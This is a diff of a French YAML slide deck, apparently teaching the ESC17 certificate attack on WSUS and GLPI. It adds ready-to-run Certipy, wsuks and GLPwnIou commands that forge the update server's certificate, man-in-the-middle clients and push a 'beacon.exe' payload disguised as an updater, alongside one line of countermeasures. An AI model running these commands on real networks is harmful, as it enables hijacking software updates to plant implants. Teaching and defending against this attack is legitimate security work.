@@ -39,6 +39,7 @@ sections:
       - "**Parade** : retirer le SAN libre des modèles serveur, épingle (pinning) des certificats sur WSUS (possible depuis 2021), segmentation."
   - titre: Outils
     points:
-      - "`wsuks` — chaîne complète WSUS (demande de certificat, faux serveur, update)"
-      - "`GLPwnIou` — variante GLPI"
-      - "`certipy req -ca REDFISH-CA -template ServeurWeb -upn wsus.domaine.lab`"
+
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -stdout` — Certipy ≥ 5 détecte ESC17 (sujet fourni, EKU Server Authentication, droits d'inscription larges)."
+      - "`certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ServeurWeb -subject 'CN=wsus.domaine.lab' -dns wsus.domaine.lab -out wsus.pfx` — un certificat pour le nom du serveur WSUS."
+      - "`wsuks -u utilisateur@domaine.lab -p mdp -d domaine.lab --dc-ip 10.0.0.10 --only-discover` repère les clients ; `sudo wsuks -t 10.0.0.50 --WSUS-Server wsus.domaine.lab --tls-cert wsus.pem` fait le MITM et pousse la commande ; variante GLPI : `glpwniou --advertise https://glpi.domaine.lab/deploy --port 443 --tls --payload-file beacon.exe --run-name updater.exe`."
